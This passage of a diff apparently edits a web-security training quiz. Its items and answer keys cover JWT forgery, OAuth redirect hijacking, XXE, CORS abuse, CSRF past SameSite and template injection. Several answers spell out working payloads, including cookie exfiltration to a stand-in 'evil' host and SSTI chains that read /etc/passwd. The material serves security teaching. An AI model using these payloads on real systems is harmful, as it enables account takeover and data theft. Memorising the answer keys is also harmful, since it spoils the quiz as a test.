-   ex:"Recognise the file-naming param, then beat the filter: ....// defeats a one-pass strip; URL- and double-encoding beat decode-based filters; %00 and overlong UTF-8 are older, often-patched tricks."},
- sspp:{type:"steps", q:"API: server-side prototype pollution.",
-   steps:[
-    {type:"mc", q:"You add  \"__proto__\":{\"role\":\"x\"}  to a JSON body, and a LATER unrelated response shows role:x on an object you never touched. What is it?", o:["Server-side prototype pollution — every object now inherits it","Mass assignment — you set a real field on one object","A reflected value echoed straight back to you","A JSON parser type-confusion on the body"], a:0, ok:"A property you never set on THAT object appeared → inherited from a polluted Object.prototype. Mass assignment sets one real field; this leaks onto ALL objects."},
-    {type:"mc", q:"What turns that from cosmetic into critical?", o:["Some later code reads your property as config or a flag","The value is reflected into the page as HTML (XSS)","The pollution survives a full server restart","Enough objects inherit it to exhaust memory"], a:0, ok:"Impact is a gadget: a trusted property the app or a library later consumes — a child_process option, isAdmin, a template setting."}],
-   hint:"Detection is easy; impact is about WHICH inherited property some later code actually trusts.",
-   ex:"Server-side PP: the probe proves pollution; the exploit finds a gadget — a property a library reads (spawn options, template config, an auth flag) — so your injected default flips real behaviour."},
- nosq:{type:"sort", q:"NoSQL (Mongo) operator injection — sort each operator by what it gets you.",
-   bins:["Bypass a login compare","Leak a KNOWN field","Run server-side JS"],
-   items:[
-     {t:"$ne — {\"password\":{\"$ne\":\"\"}}", b:0},
-     {t:"$in — {\"user\":{\"$in\":[\"admin\",\"root\"]}}", b:0},
-     {t:"$regex — {\"user\":{\"$regex\":\"^adm\"}}", b:1},
-     {t:"$where — \"this.secret.length>8\"", b:2}],
-   hint:"One operator short-circuits a comparison, one probes a field prefix-by-prefix, one runs raw JavaScript.",
-   ex:"$ne/$in bypass an auth comparison; $regex leaks a known field one prefix at a time; $where runs server-side JS (this.x) to roam unknown fields and logic."},
- // ---- 📜 LORE SCROLLS — mixed formats (mc / sort / order / line) ----
- csp:{type:"mc", q:"A response sets  Content-Security-Policy: script-src 'self' 'unsafe-inline'. Which attack does that directly unlock?",
-   o:["An injected inline <script> or onerror= handler runs","eval(userInput) executes — but that needs 'unsafe-eval'","A script loaded from any external domain runs","Reading a cross-origin JSON response via fetch()"], a:0,
-   hint:"'unsafe-inline' governs inline / handler execution; 'unsafe-eval' governs string→code sinks. Different directives.",
-   ex:"'unsafe-inline' lets your injected inline script or event handler fire. eval() needs 'unsafe-eval'; external scripts need the domain in script-src; cross-origin reads are a CORS matter — none follow from unsafe-inline alone."},
- csti:{type:"line", q:"Client-side template injection. Click the line that proves your input is EVALUATED, not just echoed.",
-   code:["<input name='q' value='{{7*7}}'>","<div ng-app>Results for: {{7*7}}</div>  → renders: Results for: 49","<script src='/js/angular.js'><\/script>","<meta name='q' content='49'>"], a:1,
-   hint:"Echoing shows {{7*7}} verbatim. Which line shows the engine turning it INTO 49?",
-   ex:"ng-app + the {{7*7}} that renders as 49 is the live binding: input lands inside an AngularJS expression context. The angular.js tag only hints; line 2 is where your expression actually runs."},
- jwta:{type:"order", q:"JWT algorithm confusion (RS256 → HS256). Order the attack.",
-   items:["Obtain the server's RS256 PUBLIC key","Change the token header to alg: HS256","HMAC-sign the token using that public key as the secret","Send it — the server HMAC-verifies with the key it trusts"],
-   hint:"The server will verify with whatever algorithm the header claims, using the only key it has — the public one.",
-   ex:"If the server honours header.alg, flip RS256→HS256 and HMAC-sign with the PUBLIC key (which you know). It verifies HS256 with that key and accepts your forgery. Pinning algorithms:['RS256'] kills it."},
- ssrfw:{type:"line", q:"SSRF allowlist by IP. Click the line a DNS-rebinding attack abuses (the check-then-fetch gap).",
-   code:["const ip = await dns.lookup(host);","if (BLOCKED.includes(ip)) return res.sendStatus(400);","// …later, resolved again independently…","const r = await fetch('http://' + host + '/');"], a:3,
-   hint:"The IP was checked once on line 1. When does the app resolve the hostname a SECOND time?",
-   ex:"fetch('http://'+host) on line 4 re-resolves the hostname, independent of the checked lookup. Rebinding returns an allowed IP for the check, then 169.254.169.254 for the fetch. Fix: resolve once, fetch the pinned IP."},
- idbg:{type:"mc", q:"A 500 page shows a Python traceback whose last frame is  pickle.loads(cookie_data). What's the finding?",
-   o:["Insecure deserialization — pickle.loads on attacker data is RCE","SQL injection — the ORM built a bad query","Harmless — a stack trace can't be exploited","Reflected XSS — the error page echoes your input"], a:0,
-   hint:"Read the function literally: what does it DO with your cookie?",
-   ex:"pickle.loads on attacker-controlled cookie data is insecure deserialization → RCE gadget territory. Stack traces are a map: the class and function names point straight at the attack surface."},
- ibak:{type:"sort", q:"Recon output — sort each finding: does it hand you fetchable source / a secret, or is it only a hint?",
-   bins:["Fetchable source / secret","Only a hint"],
-   items:[
-     {t:"/.git/ is served — /.git/config and objects fetch (no listing)", b:0},
-     {t:"HTML comment: <!-- old build at /app.js.bak -->", b:0},
-     {t:"robots.txt: Disallow: /admin", b:1},
-     {t:"Server: Werkzeug/2.0.1 response header", b:1}],
-   hint:"Some findings let you GET the source or a secret directly; others only name a path or fingerprint the stack.",
-   ex:"A served /.git lets you reconstruct the repo (git-dumper); a .bak is raw source. robots Disallow lines and a Server header are hints / fingerprints, not disclosures on their own."},
- dpm:{type:"line", q:"A postMessage handler. Click the line an attacker-owned origin slips through.",
-   code:["window.addEventListener('message', function (e) {","  if (e.origin.endsWith('trusted.com')) {","    location = e.data;","  }","});"], a:1,
-   hint:"endsWith('trusted.com') is true for more hostnames than you'd think.",
-   ex:"endsWith('trusted.com') passes eviltrusted.com and nottrusted.com — origins an attacker can register. Then e.data flows into location (the sink). Fix: e.origin === 'https://trusted.com', an exact match."},
- corn:{type:"mc", q:"A target returns  Access-Control-Allow-Origin: null  with credentials. How does an attacker page get its Origin to be 'null' so this fires?",
-   o:["Send the request from a sandboxed iframe (sandbox allow-scripts)","Set the Origin header to null by hand in fetch()","Serve the page from a subdomain of the target","Switch the Origin header off in the victim's browser"], a:0,
-   hint:"Browsers forbid scripts from setting Origin themselves — but some contexts legitimately send Origin: null.",
-   ex:"A sandboxed iframe (or a data: URL / certain redirects) carries Origin: null. With ACAO: null + credentials, your page reads the victim's authenticated response. You can't just set Origin yourself from fetch()."},
- ptenc:{type:"mc", q:"A filter removes ../, %2e%2e%2f and double-encodings, decoding RECURSIVELY until stable. Which input still traverses on a vulnerable stack?",
-   o:["%c0%ae%c0%ae%c0%af — overlong UTF-8 the decoder leaves alone","..%252f%252e — just more double-encoding","../../ written in capital letters","..%2f%2e%2e — plain single-encoding"], a:0,
-   hint:"Every CANONICAL encoding gets normalised away. Reach for a non-canonical one the decoder mishandles.",
-   ex:"Overlong UTF-8 (%c0%ae = '.') is non-canonical, so a recursive decoder may skip it while the OS still reads ../. Stack-dependent and often patched, but the go-to once all standard encodings are filtered."},
+     {t:"/app.py~ — an editor backup served as plain text", b:0},
+     {t:"/.env is served — DB creds and API keys in the clear", b:0},
+     {t:"/.git/ is served — git-dumper rebuilds the whole repo", b:0},
+     {t:"sitemap.xml lists /admin and /api endpoints", b:1},
+     {t:"X-Powered-By: PHP/7.4 response header", b:1}],
+   hint:"Some of these ARE the source or secret; others only point at where to look next.",
+   ex:"An editor backup (app.py~), a served /.env, and a served /.git hand you source or secrets directly (git-dumper reconstructs the repo). A sitemap and an X-Powered-By header only tell you where/what, not the contents."},
+ dpm:{type:"line", q:"A postMessage handler with NO origin check. Click the line that turns attacker data into code execution.",
+   code:["window.addEventListener('message', e => {",
+         "  const cfg = JSON.parse(e.data);",
+         "  eval(cfg.theme);   // 'applies the theme'",
+         "});"], a:2,
+   hint:"Any page can postMessage here (no origin check). Pick the line that runs the message AS code.",
+   ex:"No origin check means any site can message this frame; eval(cfg.theme) then runs attacker-supplied JSON as code → DOM-based code execution. The sink (eval) is the exploit; the missing origin check is what lets anyone reach it. Fix: validate e.origin AND never eval message data."},
+ corn:{type:"mc", q:"A target REFLECTS whatever Origin you send into Access-Control-Allow-Origin and sets Allow-Credentials: true. From evil.com, how do you read the victim's data?",
+   o:["fetch with credentials:'include' — ACAO is reflected back as evil.com",
+      "You can't — using credentials requires a STATIC ACAO value, never a reflected one",
+      "Only a subdomain of the target is allowed to read it in this setup",
+      "Flip Allow-Credentials to false yourself to unlock the response body"], a:0,
+   hint:"The server echoes whatever Origin you send — so send yours, with the victim's cookies attached.",
+   ex:"Origin reflection + Allow-Credentials:true is the critical CORS bug: your evil.com page does fetch(target,{credentials:'include'}), the server reflects Origin: evil.com into ACAO, and you read the victim's authenticated response. Allow-Credentials is server-set; the reflection (vs a static domain) is exactly what makes it exploitable."},
+ ptenc:{type:"mc", q:"A filter URL-decodes the input ONCE, then blocks any '../'. The web server ALSO URL-decodes once before touching the filesystem. Which input traverses?",
+   o:["..%252f..%252f — double-encoded, one layer peels per decode",
+      "..%2f..%2f — single-encoded, the filter's decode turns it to ../",
+      "../../ — plain traversal, blocked by the filter immediately",
+      "%2e%2e/ — encoded dots but a literal slash, decodes to ../"], a:0,
+   hint:"Count the decodes: the filter decodes once, the server decodes once = two passes. How many layers must survive the FILTER?",
+   ex:"Double-encoding (..%252f) survives because the filter's single decode turns %252f → %2f (still not ../, so it passes), then the server's own decode turns %2f → / at the filesystem. Single-encoding and plain ../ normalise to ../ at the filter and get blocked. Match the encoding depth to the number of decode passes."},
 
  // ==== batch 2 (2026-12-14) : 📜 scrolls = FIX-THE-BROKEN (mc) ============================
- fxcmd:{type:"mc", q:"Broken: a shell-command injection sends  /home/carlos/secret  as the command and gets 'permission denied'. What's the fix?",
-   o:["Prepend a verb: cat /home/carlos/secret  (a bare path makes the shell try to EXECUTE the file)",
-      "URL-encode the slashes as %2f",
-      "Wrap the path in quotes: '/home/carlos/secret'",
-      "Prefix it with sudo"], a:0,
-   hint:"A command is a VERB + a target. A path with no verb = 'run this file as a program'.",
-   ex:"A bare path tells the shell to execute the file → permission denied (it's data, not a program). Lead with a verb: cat to read, rm to delete. Encoding, quoting and sudo don't supply the missing verb."},
- fxclb:{type:"mc", q:"Broken: CL.TE smuggle, but the back-end never processes your smuggled prefix. You suspect the outer Content-Length is off by the blank line. Fix?",
-   o:["Recount Content-Length over EVERY byte through the chunk terminator — each CRLF is 2 bytes, and the final 0\\r\\n\\r\\n counts",
-      "Turn off 'Update Content-Length' and let Burp recompute it",
-      "Add a second Content-Length header with a bigger value",
-      "Change Transfer-Encoding to gzip"], a:0,
-   hint:"Content-Length is an exact byte count. CRLF = 2 bytes; the terminating 0 chunk and its blank line count too.",
-   ex:"A one-byte CL error kills the desync. Count every byte through the chunk terminator (each CRLF = 2). Letting Burp auto-update fights your deliberate framing; a second CL or gzip is a different attack. This exact miscount is the classic CL.TE wall."},
- fxurl:{type:"mc", q:"Broken: your exfil runs in a URL param — ...?x=fetch('//evil/?c='+document.cookie) — and the + arrives as a SPACE, breaking it. Fix?",
-   o:["Percent-encode the + as %2B so it survives the URL layer as a literal +",
-      "Replace the + with a comma",
-      "Double-encode the whole value as %25...",
-      "Write it as two pluses: ++"], a:0,
-   hint:"In a query string, a raw + decodes to a space before the JS ever sees it.",
-   ex:"A + in a URL query becomes a space on decode; %2B survives as a literal +. A comma changes the JS, double-encoding over-shoots a single layer, ++ is just two spaces."},
- fxread:{type:"mc", q:"Broken: Tornado SSTI  {{ os.popen('cat /home/carlos/secret') }}  prints  <os._wrap_close object...>  instead of the file. Fix?",
-   o:["Add .read():  {{ os.popen('cat /home/carlos/secret').read() }}",
-      "Swap popen for os.system('cat /home/carlos/secret')",
-      "Use a {% %} block instead of {{ }}",
-      "Wrap it in str(): {{ str(os.popen(...)) }}"], a:0,
-   hint:"popen returns a file-like OBJECT; you have to read the text out of it.",
-   ex:".read() turns popen's object into the output string the template prints. os.system returns the exit code (0), {% %} runs without printing, and str() on the object prints its repr, not the file."},
- fxproto:{type:"mc", q:"Broken: a prototype-pollution gadget reaches eval(), but  ?__proto__[sequence]=alert(1)  throws instead of firing. Fix?",
-   o:["Append a trailing -  →  ?__proto__[sequence]=alert(1)-  so a binary operator consumes the token eval appends",
-      "Use dot form: ?__proto__.sequence=alert(1)",
-      "Base64-encode alert(1)",
-      "End it with a semicolon: alert(1);"], a:0,
-   hint:"eval concatenates something after your value; a trailing operator forces the adjacent token to evaluate.",
-   ex:"Without the trailing -, eval sees alert(1) glued to a trailing token (alert(1)undefined…) and throws. A binary - forces evaluation of the adjacent token. Dot-notation, base64 and a semicolon don't fix the concatenation."},
- fxscr:{type:"mc", q:"Broken: you inject into an existing script block as a JS string, and your payload must contain a closing-script-tag sequence as DATA — but the block keeps ending early. Fix?",
-   o:["Split the sequence so the HTML tokenizer never sees it intact (string concatenation)",
-      "Percent-encode it as %3C%2Fscript%3E",
-      "Hide it inside a /* */ comment",
-      "Rely on the JS string quotes to contain it"], a:0,
-   hint:"The HTML tokenizer scans raw bytes for the closing tag BEFORE JS runs — quotes don't protect it.",
-   ex:"The tokenizer ends the script element on a raw closing-script sequence regardless of JS quotes. Split it with concatenation so it's never intact. Encoding, comments and quotes don't stop the tokenizer inside an already-open script."},
- fxcors:{type:"mc", q:"Broken: your CORS exploit does  fetch('https://victim/accountDetails').then(r=>r.text())…  and gets an empty / unauthenticated response. Fix?",
-   o:["Add {credentials:'include'} so the victim's session cookie rides the request",
-      "Add mode:'no-cors' to the fetch",
-      "Set the Origin header to the victim's host by hand",
-      "Switch to XMLHttpRequest"], a:0,
-   hint:"Reading authenticated data cross-origin needs the request to CARRY credentials (and the server to allow them).",
-   ex:"Without credentials:'include' the request is anonymous, so there's nothing sensitive to read. no-cors makes the response opaque (unreadable), you can't set Origin yourself, and XHR has the same requirement (withCredentials=true)."},
+ fxcmd:{type:"line", q:"Broken: your shell-command injection runs but returns nothing. Click the payload that actually hands back the file contents.",
+   code:["/home/carlos/secret  — a bare path (the shell tries to EXECUTE it)",
+         "cat /home/carlos/secret  — a verb that reads the file",
+         "; /home/carlos/secret  — a separator, but still runs the file",
+         "echo /home/carlos/secret  — prints the path, not its contents"], a:1,
+   hint:"A command is a VERB + a target. A bare path means 'run this file as a program'.",
+   ex:"cat reads the file's contents; a bare path (with or without a separator) tells the shell to execute the file → permission denied. echo prints the literal path string, not the file. Lead with the right verb (cat to read, rm to delete)."},
+ fxclb:{type:"mc", q:"Broken: your CL.TE smuggle never reaches the back-end and you suspect the outer Content-Length. Which fix is right?",
+   o:["Recount it over every byte through the terminator — each CRLF is 2",
+      "Let Burp's 'Update Content-Length' recompute the value for you automatically",
+      "Add a second, larger Content-Length header just to be safe",
+      "Switch to TE.CL and swap which of the two headers lies"], a:0,
+   hint:"Content-Length is an exact byte count: CRLF = 2 bytes, and the terminating 0 chunk and its blank line count too.",
+   ex:"A one-byte CL error kills the desync. Count every byte through the chunk terminator (each CRLF = 2; the 0-chunk + blank line count). Burp's auto-update fights your deliberate mis-framing; a second CL or a TE.CL swap is a different attack. The chunk-counter tool makes this exact."},
+ fxurl:{type:"mc", q:"Broken: your exfil is  //evil/?c=<document.cookie>  built in JS, but everything after the first  &  in the cookie is lost. Fix?",
+   o:["encodeURIComponent(document.cookie) before putting it in the query",
+      "Replace every & in the cookie with the literal word 'and' beforehand",
+      "Wrap the cookie value in single quotes inside the URL string",
+      "Double-encode the whole URL so the & gets protected twice over"], a:0,
+   hint:"A raw & starts a new query parameter — and cookies are full of &, =, ;. Encode them for the query layer.",
+   ex:"encodeURIComponent escapes &, =, ; and + so the whole cookie survives as one query value. Replacing & by hand misses the other delimiters, quotes don't help in a URL, and double-encoding corrupts the value the receiver reads."},
+ fxread:{type:"line", q:"Jinja2 SSTI: {{ config }} dumps settings but you need to READ /etc/passwd. Click the payload that returns the file's contents.",
+   code:["{{ config }}  — dumps settings, but never the file",
+         "{{ ''.__class__.__mro__ }}  — shows the class tree, no file yet",
+         "{{ cycler.__init__.__globals__.os.popen('cat /etc/passwd').read() }}",
+         "{{ 7*'7' }}  — string repetition, no file access at all"], a:2,
+   hint:"You have to climb from a built-in object to os, call popen, and .read() the result into text.",
+   ex:"The chain cycler.__init__.__globals__.os.popen(...).read() reaches os and reads the file text. {{config}} and __mro__ are recon that reveal the path to os; 7*'7' just repeats a string. The .read() is essential — popen returns a file object, not text."},
+ fxproto:{type:"mc", q:"Broken: your probe  ?__proto__.isAdmin=true  does nothing, but the app parses query strings with qs/Express. Fix?",
+   o:["Bracket form: ?__proto__[isAdmin]=true — qs builds a nested object",
+      "Quote the key as ?__proto__.'isAdmin'=true to force it to a string",
+      "Use ?constructor.isAdmin=true instead of __proto__ entirely",
+      "URL-encode the dots as %2E so the parser escapes them safely"], a:0,
+   hint:"Dotted keys are often flat to these parsers; BRACKET notation is what builds the nested object they merge onto the prototype.",
+   ex:"qs/Express turn __proto__[isAdmin] into a nested object that merges onto Object.prototype; a flat dotted key usually becomes a literal property name, no nesting. Quoting and URL-encoding don't create nesting; constructor.prototype is the other route but needs its own bracket path."},
+ fxscr:{type:"line", q:"Broken: your input lands inside  <script>var x='HERE';<\/script>. Click the input that breaks out to run your own JS.",
+   code:["'; alert(1); var y='  — close the string, run code, re-open a string",
+         "<\/script><script>alert(1)<\/script>  — but you're inside a JS string",
+         "\\'; alert(1)//  — the backslash escapes your own quote",
+         "alert(1)  — plain, stays inside the string literal as data"], a:0,
+   hint:"You're inside a single-quoted JS string. What closes the string AND the statement, then keeps the rest valid?",
+   ex:"'; alert(1); var y=' closes the string, runs your statement, then re-opens a string so the trailing code parses. A <\/script> breakout is for HTML context, not inside a JS string; a leading backslash escapes your own quote (neutralising it); plain alert(1) stays quoted as data."},
+ fxcors:{type:"mc", q:"Broken: your CORS exploit READS the victim's /account JSON fine, but the data never reaches your server. The read works; the exfil doesn't. Fix?",
+   o:["POST the parsed response to your server (fetch //evil with the body)",
+      "Add mode:'no-cors' to the read so the response finally becomes readable",
+      "console.log it — you'll read it from the victim's own devtools later",
+      "Set document.domain to the target so the exfil counts as same-origin"], a:0,
+   hint:"Reading the data in the victim's browser isn't the goal — you have to SEND it somewhere you control.",
+   ex:"After reading the cross-origin JSON, exfiltrate it: fetch('//evil/?d='+encodeURIComponent(data)) or a POST to your server. no-cors makes the response OPAQUE (unreadable), console.log stays in the victim's browser, and document.domain can't bridge unrelated origins."},
 
  // ==== batch 2 : 🧰 chests = 3-STEP BREACH (steps) =======================================
  brjwt:{type:"steps", q:"Breach: forge an admin session from a JWT. Three moulds.",
    steps:[
-     {type:"mc", q:"Mould 1 — the opening. The header is {\"alg\":\"HS256\"}. You set alg to 'none' and the server still accepts the token. What does that mean?",
-      o:["The server honours header.alg and skips verification when it's 'none' — forge freely","It uses RS256, so you need the private key","Tokens are encrypted, not just signed","The HMAC secret is strong"], a:0, ok:"The server trusts header.alg — 'none' turns verification off."},
-     {type:"mc", q:"Mould 2 — the payload. How do you make yourself admin?",
-      o:["Edit the payload claim (sub/role → administrator) and re-base64url it","Brute-force the HMAC secret first","Replace the whole token with a random string","Add an 'admin: true' HTTP header"], a:0, ok:"Change the role claim in the payload segment."},
-     {type:"mc", q:"Mould 3 — delivery. How is a 'none' token sent?",
-      o:["header.payload. with an EMPTY third segment — keep the trailing dot","header.payload.signature with a made-up signature","header.payload with no trailing dot","gzip the token first"], a:0, ok:"Three segments, empty signature, trailing dot kept."}],
-   hint:"none = no verification → edit the claim → send with an empty signature segment.",
-   ex:"alg:none takeover: confirm the server honours it, edit the role claim, send header.payload. with an empty signature (trailing dot intact). If 'none' is filtered, try case variants (None/nOnE). Server-side algorithm pinning kills it."},
+     {type:"mc", q:"Mould 1 — the server rejects alg:none but ACCEPTS alg:nOnE. Why does the casing slip through?",
+      o:["A case-sensitive blocklist — the library still reads nOnE as 'none'","nOnE is a separate algorithm that falls back to a weak default key","The server quietly upgraded it to RS256 on the odd casing","The token is now encrypted rather than only being signed"], a:0, ok:"Case-only filters miss nOnE/None — JWT libs lowercase the alg before matching."},
+     {type:"mc", q:"Mould 2 — verification is now off. Which part do you edit, and what must stay valid?",
+      o:["Edit role→administrator; keep both segments valid base64url","Edit the signature segment itself so that it spells 'administrator'","Add a 'none':true field into the JWT header object","Change the 'typ' header from JWT to something like admin"], a:0, ok:"Change the role CLAIM in the payload; the signature is irrelevant under none, but base64url must still decode."},
+     {type:"mc", q:"Mould 3 — how is the none token serialized on the wire?",
+      o:["header.payload. — a trailing dot, empty third segment","header.payload with the third segment removed completely","header.payload.0 — a literal zero for the signature part","A single base64url blob of the whole JSON, with no dots"], a:0, ok:"Keep the trailing dot: header.payload. — three segments, the signature empty."}],
+   hint:"Case-flip to dodge a 'none' filter → edit the role claim → send header.payload. with the trailing dot.",
+   ex:"alg:none forgery: if 'none' is filtered, try case variants (nOnE/None) — libs lowercase before checking. Edit the role claim in the payload, re-base64url, send header.payload. with an empty signature (trailing dot kept). Algorithm pinning server-side kills it."},
  broauth:{type:"steps", q:"Breach: take over a victim's account via OAuth. Three moulds.",
    steps:[
-     {type:"mc", q:"Mould 1 — the flaw. At /auth you change redirect_uri to https://your-server and the flow still proceeds. What is it?",
-      o:["redirect_uri isn't strictly validated — the auth code will be delivered wherever you point it","The client_secret leaked","The id_token is unsigned","PKCE is disabled"], a:0, ok:"Loose redirect_uri → you control where the code lands."},
-     {type:"mc", q:"Mould 2 — the loot. What do you capture at your server?",
-      o:["The victim's authorization 'code' query parameter","The victim's password","The server's private key","Only a CSRF token"], a:0, ok:"The code arrives in the redirect to your server."},
-     {type:"mc", q:"Mould 3 — delivery. How does a stolen code become their session?",
-      o:["Replay the code against the REAL callback to finish the exchange as the victim","Decode the code as a JWT","POST it to /logout","Email it to support"], a:0, ok:"Replay on the genuine callback → logged in as them."}],
-   hint:"loose redirect → steal the code → replay it on the real callback.",
-   ex:"redirect_uri hijack: send the victim through /auth with your redirect, capture their code, replay it on the legitimate callback to assume their session. Exact-match redirect_uri validation is the fix."},
+     {type:"mc", q:"Mould 1 — redirect_uri must START WITH https://client.com. Which value still delivers the code to YOU?",
+      o:["https://client.com.evil.com/ — the prefix passes, DNS is yours","https://evil.com/?next=client.com — the trusted name sits in the query","https://client.co/ — a lookalike domain that's one letter short","https://client.com/account — the genuine intended callback path"], a:0, ok:"A prefix check passes client.com.evil.com — a host you own that merely STARTS with the allowed string."},
+     {type:"mc", q:"Mould 2 — the flow reaches your server. In which parameter does the loot arrive, and in what form?",
+      o:["?code=… in the redirect query — a short-lived auth code","?access_token=… right there in the URL fragment every time","A Set-Cookie carrying the victim's entire session value","A POST body that contains the victim's hashed password"], a:0, ok:"The authorization CODE lands in your redirect's ?code= query — short-lived, single-use."},
+     {type:"mc", q:"Mould 3 — you hold the victim's code. How do you turn it into THEIR session?",
+      o:["Feed the code to the genuine /callback?code=… as yourself","Base64-decode the code — it already contains the session","Exchange it directly at /token using your own client_secret offline","Submit the code into the login form's password field"], a:0, ok:"Replay the code on the legitimate /callback — the server exchanges it and logs YOU in as the victim."}],
+   hint:"prefix-check bypass → capture ?code= at your server → replay it on the genuine callback.",
+   ex:"OAuth takeover via loose redirect_uri: a prefix/substring check passes client.com.evil.com; the victim's auth code lands at your server; replay it on the real /callback to complete the exchange as them. Exact-match redirect_uri is the fix."},
  brxxe:{type:"steps", q:"Breach: read /etc/passwd via blind XXE. Three moulds.",
    steps:[
-     {type:"mc", q:"Mould 1 — the route. Inline <!ENTITY> definitions in the body are blocked. Now what?",
-      o:["Host an EXTERNAL DTD and load it with a parameter entity from the body","Give up — XXE needs inline entities","Smuggle the path in a CDATA section","Switch the body to JSON"], a:0, ok:"An external DTD sidesteps the inline block."},
-     {type:"mc", q:"Mould 2 — the DTD. Which shape exfiltrates the file out-of-band?",
-      o:["%file reads the target; %eval builds an %error entity referencing %file in a bad path; the parse error leaks it","A single <!ENTITY xxe SYSTEM 'file:///etc/passwd'>","An XSLT stylesheet","A billion-laughs nest"], a:0, ok:"file → eval → error chain carries the contents out."},
-     {type:"mc", q:"Mould 3 — delivery. How does the body trigger it?",
-      o:["The DOCTYPE declares %xxe pointing at your hosted DTD, then invokes %xxe; %eval; %error;","Paste the DTD inline after all","Upload the DTD as a file","Reference it over FTP only"], a:0, ok:"The DOCTYPE loads your DTD and invokes the entities."}],
-   hint:"external DTD (parameter entities) → file/eval/error chain → DOCTYPE loads and invokes it.",
-   ex:"Blind/OOB XXE: host exploit.dtd with %file/%eval/%error and a body whose DOCTYPE loads it and calls the entities. The forced parse error (or a Collaborator hit) carries the file out. In-band XXE would just reflect it in the response."},
- brcsrf:{type:"steps", q:"Breach: change the victim's email via CSRF. Cookies are SameSite=Lax. Three moulds.",
+     {type:"mc", q:"Mould 1 — it's truly blind (no reflection) and a basic SYSTEM entity brings no Collaborator hit. Why host an EXTERNAL DTD?",
+      o:["Parameter entities can't nest in the internal subset — an external DTD can","External DTDs are simply faster for the parser to fetch, parse and cache here","The internal subset can't contain a <!DOCTYPE> declaration at all","Only an external DTD is permitted to reference file:// URLs safely"], a:0, ok:"XML forbids parameter-entity references inside the internal subset's markup — the file→eval→error chain must live in an external DTD."},
+     {type:"mc", q:"Mould 2 — on your hosted DTD, which single piece makes the file contents LEAK?",
+      o:["An %error entity that puts %file inside an invalid SYSTEM path","A %file entity that merely reads file:///etc/passwd all on its own","An <!ENTITY SYSTEM 'http://collab'> ping that carries no data","A CDATA block wrapping the entire DTD, purely for safety"], a:0, ok:"The %error entity forces the file contents into an invalid path so the parser error spills them."},
+     {type:"mc", q:"Mould 3 — the forced parse error shows in the HTTP response. What are you reading, concretely?",
+      o:["An error whose message embeds /etc/passwd in the bad path","A base64 blob you then decode out of the Collaborator DNS log","The raw file streamed back in the response body, verbatim","A timing delay that's proportional to the file's total size"], a:0, ok:"The error-based channel returns the file contents inside the parser's error message."}],
+   hint:"external DTD (parameter entities live there) → a %file/%eval/%error chain → read the file from the forced error message.",
+   ex:"Blind error-based XXE: host a DTD whose %error entity forces %file's contents into an invalid SYSTEM path; the parser's error message (returned in the response) carries /etc/passwd out. Parameter entities can't do this from the internal subset, so the DTD must be external."},
+ brcsrf:{type:"steps", q:"Breach: change the victim's email via CSRF. Cookies are SameSite=Lax and the action is POST-only. Three moulds.",
    steps:[
-     {type:"mc", q:"Mould 1 — the delivery class. The change also accepts GET. Under SameSite=Lax, which carries the cookie?",
-      o:["A top-level navigation that issues a GET (Lax sends cookies on top-level safe requests)","A cross-site fetch() with credentials:'include'","An <img> subresource to the endpoint","An XHR with withCredentials"], a:0, ok:"Lax sends cookies on top-level GET navigations."},
-     {type:"mc", q:"Mould 2 — the payload. What goes on your exploit page?",
-      o:["Set window.location (or auto-submit a GET form) to /change-email?email=attacker@evil","A fetch POST with a JSON body","An iframe of the account page","A service worker"], a:0, ok:"A top-level GET to the action URL."},
-     {type:"mc", q:"Mould 3 — firing it. How does it run for the victim?",
-      o:["Host it on your exploit server and get the logged-in victim to open the page","Email them the raw cookie","Run it from your own session","Ask them to paste a token"], a:0, ok:"Victim opens it → their browser makes the request with their cookie."}],
-   hint:"Lax → top-level GET navigation → host it and lure the logged-in victim.",
-   ex:"CSRF under SameSite=Lax: because Lax still attaches cookies to top-level GET navigations, drive the state change as a top-level GET from a page the victim opens. A background fetch/XHR/img won't carry the Lax cookie cross-site."},
+     {type:"mc", q:"Mould 1 — a plain cross-site POST form fails under Lax. The framework honours a _method override param. What's the move?",
+      o:["Top-level GET with _method=POST — Lax sends the cookie, app sees a POST","Send an ordinary cross-site fetch POST, with credentials:'include' set on it","Add an X-HTTP-Method-Override: POST header from an injected <img>","Resubmit the POST form inside a hidden same-site iframe to fool Lax"], a:0, ok:"Method override (_method=POST) turns a Lax-friendly top-level GET into the POST the action needs."},
+     {type:"mc", q:"Mould 2 — what exactly goes on your exploit page to fire that at top level?",
+      o:["window.location = /change-email?_method=POST&email=attacker@evil","An auto-submitting <form method=POST> aimed at the endpoint","A fetch() call with mode:'no-cors' to the change endpoint","An <iframe> whose src points at the account settings page"], a:0, ok:"A top-level navigation (window.location) to the GET+override URL — not a POST form Lax would strip."},
+     {type:"mc", q:"Mould 3 — why does that GET carry the session cookie when a POST form wouldn't?",
+      o:["Lax attaches cookies to top-level GET navigations, not cross-site POSTs","The _method parameter signals the browser to resend every single cookie","GET requests are fully exempt from SameSite restrictions","The override header downgrades the cookie to SameSite=None"], a:0, ok:"Lax sends cookies on top-level GET navigations; the override makes the server act on it as a POST."}],
+   hint:"method override (_method=POST) → fire it as a top-level GET navigation → Lax attaches the cookie.",
+   ex:"SameSite=Lax bypass via method override: a top-level GET to /action?_method=POST carries the Lax cookie AND is processed as the POST the action requires. A real cross-site POST form/fetch won't get the cookie. Drive it with window.location from your exploit page."},
  brwcd:{type:"steps", q:"Breach: steal the victim's account data via web cache deception. Three moulds.",
    steps:[
-     {type:"mc", q:"Mould 1 — the confusion. /my-account returns the logged-in user's data. Which URL makes the cache mis-handle it?",
-      o:["/my-account/wcd.css — the app ignores the suffix and serves account data; the cache sees '.css'","/my-account?format=css","/static/my-account","/my-account#wcd.css"], a:0, ok:"A path suffix the origin ignores but the cache treats as static."},
-     {type:"mc", q:"Mould 2 — why it caches. Why does that store when plain /my-account wouldn't?",
-      o:["The cache keys on the static-looking extension and stores the dynamic body regardless of content","Because .css files are always public","Because the query string is unkeyed","Because cookies are stripped from .css"], a:0, ok:"Extension-based caching stores the authenticated body."},
-     {type:"mc", q:"Mould 3 — getting THEIR data. How do you capture the victim's, not your own?",
-      o:["Lure the logged-in victim to request that URL so THEIR response is cached, then fetch the cached copy","Request it yourself while logged out","Poison the Host header","Brute-force account IDs"], a:0, ok:"The victim's authed response is cached under the static key; you read it."}],
-   hint:"static-looking suffix the origin ignores → the victim's authed body gets cached → you fetch it.",
-   ex:"Web cache deception: a path like /my-account/wcd.css serves dynamic account data but is cached as a static file. Lure the victim so THEIR response is cached, then read the cached copy. (Distinct from cache POISONING, which injects a malicious response.)"},
